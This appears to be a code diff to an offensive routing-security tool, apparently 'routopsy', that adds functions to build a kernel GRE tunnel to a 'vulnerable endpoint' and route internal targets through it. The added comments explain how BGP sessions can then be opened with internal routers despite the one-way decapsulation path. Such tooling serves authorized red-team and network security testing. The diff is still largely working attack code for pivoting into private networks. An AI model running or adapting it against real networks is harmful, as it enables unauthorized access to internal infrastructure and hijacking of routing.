@@ -27,6 +27,7 @@ from scapy.all import (
 
 import ipaddress
 import random
+import subprocess
 import time as _time
 
 import sys
@@ -263,3 +264,109 @@ def inject(target_ip, inner_src, inner_dst, iface, key=None, count=3,
                 replies.append({'responder': info['responder'], 'seq': info['seq']})
 
     return {'sent': sent, 'ident': ident, 'replies': replies}
+
+
+# ---------------------------------------------------------------------------
+# Phase 3 -- routing follow-through (kernel GRE netdev)
+#
+# inject() is scapy sending one-shot packets. To let routopsy's existing routing
+# engine (FRR, which routopsy runs in a sibling container) peer *over* the
+# vulnerable endpoint, give the OS a real kernel GRE tunnel to it and route the
+# internal target(s) through that interface. Then BGP/OSPF speak over it with no
+# engine changes -- the same trick as --vxlan-connect.
+#
+# Asymmetry to know: the endpoint decapsulates our GRE and routes the inner
+# packet inward, but it has no GRE tunnel back to us, so a reachable internal
+# speaker's replies return to our underlay address UN-encapsulated (arriving off
+# the tunnel netdev). TCP-based BGP tolerates this -- a session matches on the
+# 4-tuple regardless of which interface the reply lands on -- so BGP is the
+# reliable follow-through here. OSPF's interface-bound multicast is not expected
+# to adjacency across this asymmetric path.
+# ---------------------------------------------------------------------------
+
+GRE_IFNAME_DEFAULT = 'ropgre0'
+
+
+def gre_interface_name(name=None):
+    """Netdev name for the kernel GRE tunnel (default 'ropgre0', <=15 chars)."""
+    return name or GRE_IFNAME_DEFAULT
+
+
+def build_gre_tunnel_commands(endpoint, local_underlay, inner_cidr=None,
+                              key=None, routes=None, name=None, ttl=64):
+    """Build the ``ip`` argv lists that bring up a kernel GRE tunnel to ``endpoint``.
+
+    Returns a list of command argv lists (no shell), in order:
+      1. ip tunnel add <name> mode gre local <local_underlay> remote <endpoint>
+         ttl <ttl> [key <key>]
+      2. ip link set <name> up
+      3. ip addr add <inner_cidr> dev <name>        (only if inner_cidr given)
+      4. ip route add <route> dev <name>            (one per entry in routes)
+
+    ``local_underlay`` is our underlay IP (the GRE outer source); ``endpoint`` is
+    the vulnerable tunnel endpoint (outer destination). ``routes`` are internal
+    destinations (e.g. a BGP peer /32) to steer through the tunnel so routopsy's
+    engine reaches them via the decap. Pure/string-only for unit testing.
+    """
+    name = gre_interface_name(name)
+    add = ['ip', 'tunnel', 'add', name, 'mode', 'gre',
+           'local', str(local_underlay), 'remote', str(endpoint), 'ttl', str(int(ttl))]
+    if key is not None:
+        add += ['key', str(int(key))]
+    cmds = [add, ['ip', 'link', 'set', name, 'up']]
+    if inner_cidr:
+        cmds.append(['ip', 'addr', 'add', str(inner_cidr), 'dev', name])
+    for route in (routes or []):
+        # Pin the preferred source to our underlay IP: the endpoint has no tunnel
+        # back to us, so a reachable internal peer's replies must return to an
+        # address it can route to -- our underlay IP, not whatever the kernel
+        # would otherwise pick (e.g. a management interface).
+        argv = ['ip', 'route', 'add', str(route), 'dev', name]
+        if local_underlay:
+            argv += ['src', str(local_underlay)]
+        cmds.append(argv)
+    return cmds
+
+
+def build_gre_teardown_command(name=None):
+    """Build the ``ip tunnel del`` argv list that removes the kernel GRE netdev."""
+    return ['ip', 'tunnel', 'del', gre_interface_name(name)]
+
+
+def bring_up_gre(endpoint, dev, inner_cidr=None, key=None, routes=None,
+                 name=None, local_underlay=None, runner=None):
+    """Create + bring up a kernel GRE tunnel to ``endpoint``. Returns its name.
+
+    ``local_underlay`` defaults to ``dev``'s IPv4 address. Shells out to iproute2
+    (must run as root). ``runner`` is an injectable callable(argv) -> None for
+    tests; defaults to ``subprocess.check_call``. Cleans up a half-created
+    interface on failure.
+    """
+    name = gre_interface_name(name)
+    if local_underlay is None:
+        local_underlay = get_if_addr(dev)
+    if runner is None:
+        runner = lambda argv: subprocess.check_call(argv)
+    cmds = build_gre_tunnel_commands(endpoint, local_underlay, inner_cidr=inner_cidr,
+                                     key=key, routes=routes, name=name)
+    try:
+        for argv in cmds:
+            runner(argv)
+    except Exception:
+        try:
+            runner(build_gre_teardown_command(name))
+        except Exception:
+            pass
+        raise
+    return name
+
+
+def tear_down_gre(name=None, runner=None):
+    """Delete the kernel GRE netdev by name. Returns True on success, else False."""
+    if runner is None:
+        runner = lambda argv: subprocess.check_call(argv)
+    try:
+        runner(build_gre_teardown_command(name))
+        return True
+    except Exception:
+        return False
